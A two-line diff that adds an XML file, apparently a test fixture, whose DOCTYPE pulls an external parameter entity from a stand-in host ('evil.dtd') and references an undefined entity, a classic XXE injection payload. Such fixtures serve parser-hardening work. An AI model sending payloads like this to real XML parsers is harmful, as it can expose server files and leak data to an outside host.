@@ -1,0 +1,2 @@
+<!DOCTYPE a [<!ENTITY % pe SYSTEM "http://example.invalid/evil.dtd"> %pe;]>
+<a>&maybe;</a>
